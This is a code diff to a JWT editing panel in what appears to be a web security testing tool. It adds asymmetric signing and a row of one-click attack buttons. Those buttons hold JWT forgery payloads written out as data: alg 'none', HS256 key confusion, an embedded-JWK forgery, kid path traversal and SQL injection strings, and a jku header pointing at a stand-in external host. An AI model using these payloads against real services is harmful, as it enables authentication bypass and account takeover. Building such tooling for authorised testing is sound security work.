@@ -3,10 +3,12 @@ import {
   decodeJwt,
   extractJwtTimestamps,
   findJwtsInRequest,
+  forgeEmbeddedJwk,
   injectJwtIntoRequest,
+  isAsymmetricAlg,
   replaceJwtSpan,
   signJwt,
-  verifyJwtHmac,
+  verifyJwt,
   type DetectedJwt,
   type JwtInjectTarget,
   type JwtSignAlg,
@@ -39,9 +41,12 @@ function tryParseJsonObj(text: string): Record<string, unknown> | null {
 
 function normalizeAlg(alg: string): JwtSignAlg {
   if (alg === 'HS256' || alg === 'HS384' || alg === 'HS512') return alg;
+  if (isAsymmetricAlg(alg)) return alg;
   if (alg.toLowerCase() === 'none') return 'none';
   return 'keep';
 }
+
+const isHmac = (alg: JwtSignAlg): boolean => alg === 'HS256' || alg === 'HS384' || alg === 'HS512';
 
 function defaultDraft(): { header: string; payload: string } {
   const iat = Math.floor(Date.now() / 1000);
@@ -69,6 +74,8 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
   const [noneVariant, setNoneVariant] = useState<NoneAlgVariant>('none');
   const [secret, setSecret] = useState<string>(() => (initialFirst ? '' : 'secret'));
   const [secretIsBase64, setSecretIsBase64] = useState(false);
+  const [privateKey, setPrivateKey] = useState('');
+  const [publicKey, setPublicKey] = useState('');
   const [existingSig, setExistingSig] = useState<string>(() => initialFirst?.decoded.signatureRaw ?? '');
   const [builtToken, setBuiltToken] = useState<string>(() => initialFirst?.decoded.raw ?? '');
   const [pasteInput, setPasteInput] = useState('');
@@ -119,9 +126,8 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
       setBuiltToken('');
       return;
     }
-    if ((alg === 'HS256' || alg === 'HS384' || alg === 'HS512') && !secret) {
-      return;
-    }
+    if (isHmac(alg) && !secret) return;
+    if (isAsymmetricAlg(alg) && !privateKey.trim()) return;
     void signJwt({
       header: parsedHeader,
       payload: parsedPayload,
@@ -129,18 +135,19 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
       noneVariant,
       secret,
       secretIsBase64,
+      privateKey,
       existingSignature: existingSig,
     })
       .then(tok => {
         if (active) setBuiltToken(tok);
       })
       .catch(() => {
-        // Keep last preview cleanly when secret/base64 is temporarily incomplete.
+        // Keep last preview cleanly when the secret/key is temporarily incomplete or invalid.
       });
     return () => {
       active = false;
     };
-  }, [parsedHeader, parsedPayload, alg, noneVariant, secret, secretIsBase64, existingSig]);
+  }, [parsedHeader, parsedPayload, alg, noneVariant, secret, secretIsBase64, privateKey, existingSig]);
 
   const handleNewDraft = () => {
     const draft = defaultDraft();
@@ -190,10 +197,43 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
       noneVariant,
       secret,
       secretIsBase64,
+      privateKey,
       existingSignature: existingSig,
     });
     setBuiltToken(token);
     return token;
+  };
+
+  const patchHeader = (patch: Record<string, unknown>) => {
+    setHeaderText(prettyJson({ ...(parsedHeader ?? {}), ...patch }));
+  };
+
+  const handleAlgConfusion = () => {
+    if (!publicKey.trim()) { setErrorMsg(t('jwt.attacks.confusionNeedsKey')); return; }
+    setAlg('HS256');
+    setSecret(publicKey);
+    setSecretIsBase64(false);
+    patchHeader({ alg: 'HS256' });
+    setErrorMsg(null);
+    setNoticeMsg(t('jwt.attacks.confusionDone'));
+  };
+
+  const handleEmbeddedJwk = async () => {
+    setErrorMsg(null);
+    try {
+      const forged = await forgeEmbeddedJwk(parsedHeader ?? {});
+      setHeaderText(prettyJson(forged.header));
+      setPrivateKey(forged.privateKeyPem);
+      setAlg('RS256');
+      setNoticeMsg(t('jwt.attacks.embeddedDone'));
+    } catch (err) {
+      setErrorMsg(err instanceof Error ? err.message : String(err));
+    }
+  };
+
+  const handleJku = () => {
+    patchHeader({ jku: 'https://OOB-HOST.example/.well-known/jwks.json' });
+    setNoticeMsg(t('jwt.attacks.jkuDone'));
   };
 
   const handleVerify = async () => {
@@ -201,7 +241,8 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
     setErrorMsg(null);
     try {
       const candidate = builtToken || (await buildFreshToken());
-      const valid = await verifyJwtHmac(candidate, secret, secretIsBase64);
+      const key = isAsymmetricAlg(alg) ? publicKey : secret;
+      const valid = await verifyJwt(candidate, key, secretIsBase64);
       setVerifyState(valid ? { ok: true } : { ok: false, message: t('jwt.sign.verifyBad') });
     } catch (err) {
       const msg = err instanceof Error ? err.message : String(err);
@@ -323,11 +364,28 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
         <label className="repeater-field">
           <span>{t('jwt.sign.alg')}</span>
           <select className="input" value={alg} onChange={e => setAlg(e.target.value as JwtSignAlg)}>
-            <option value="HS256">HS256</option>
-            <option value="HS384">HS384</option>
-            <option value="HS512">HS512</option>
-            <option value="none">{t('jwt.sign.algNone')}</option>
-            <option value="keep">{t('jwt.sign.algKeep')}</option>
+            <optgroup label="HMAC">
+              <option value="HS256">HS256</option>
+              <option value="HS384">HS384</option>
+              <option value="HS512">HS512</option>
+            </optgroup>
+            <optgroup label="RSA">
+              <option value="RS256">RS256</option>
+              <option value="RS384">RS384</option>
+              <option value="RS512">RS512</option>
+              <option value="PS256">PS256</option>
+              <option value="PS384">PS384</option>
+              <option value="PS512">PS512</option>
+            </optgroup>
+            <optgroup label="ECDSA">
+              <option value="ES256">ES256</option>
+              <option value="ES384">ES384</option>
+              <option value="ES512">ES512</option>
+            </optgroup>
+            <optgroup label="—">
+              <option value="none">{t('jwt.sign.algNone')}</option>
+              <option value="keep">{t('jwt.sign.algKeep')}</option>
+            </optgroup>
           </select>
         </label>
         {alg === 'none' && (
@@ -340,7 +398,7 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
             </select>
           </label>
         )}
-        {(alg === 'HS256' || alg === 'HS384' || alg === 'HS512') && (
+        {isHmac(alg) && (
           <>
             <label className="repeater-field jwt-secret-field">
               <span>{t('jwt.sign.secret')}</span>
@@ -363,6 +421,46 @@ export function JwtPanel({ raw, onApplyRaw }: JwtPanelProps) {
             </button>
           </>
         )}
+        {isAsymmetricAlg(alg) && (
+          <div className="jwt-key-block">
+            <label className="repeater-field jwt-key-field">
+              <span>{t('jwt.sign.privateKey')}</span>
+              <textarea
+                className="input mono jwt-key-textarea"
+                rows={3}
+                value={privateKey}
+                autoComplete="off"
+                spellCheck={false}
+                placeholder={t('jwt.sign.privateKeyPlaceholder')}
+                onChange={e => setPrivateKey(e.target.value)}
+              />
+            </label>
+            <label className="repeater-field jwt-key-field">
+              <span>{t('jwt.sign.publicKey')}</span>
+              <textarea
+                className="input mono jwt-key-textarea"
+                rows={3}
+                value={publicKey}
+                spellCheck={false}
+                placeholder={t('jwt.sign.publicKeyPlaceholder')}
+                onChange={e => setPublicKey(e.target.value)}
+              />
+            </label>
+            <button type="button" className="btn btn-sm" onClick={() => void handleVerify()}>
+              {t('jwt.sign.verify')}
+            </button>
+          </div>
+        )}
+      </div>
+
+      <div className="jwt-attacks-bar">
+        <span className="muted">{t('jwt.attacks.label')}</span>
+        <button type="button" className="btn btn-xs" onClick={() => setAlg('none')}>{t('jwt.attacks.none')}</button>
+        <button type="button" className="btn btn-xs" onClick={handleAlgConfusion}>{t('jwt.attacks.confusion')}</button>
+        <button type="button" className="btn btn-xs" onClick={() => void handleEmbeddedJwk()}>{t('jwt.attacks.embeddedJwk')}</button>
+        <button type="button" className="btn btn-xs" onClick={() => patchHeader({ kid: '../../../../../../dev/null' })}>{t('jwt.attacks.kidTraversal')}</button>
+        <button type="button" className="btn btn-xs" onClick={() => patchHeader({ kid: "x' UNION SELECT 'secret" })}>{t('jwt.attacks.kidSqli')}</button>
+        <button type="button" className="btn btn-xs" onClick={handleJku}>{t('jwt.attacks.jku')}</button>
       </div>
 
       {verifyState && (
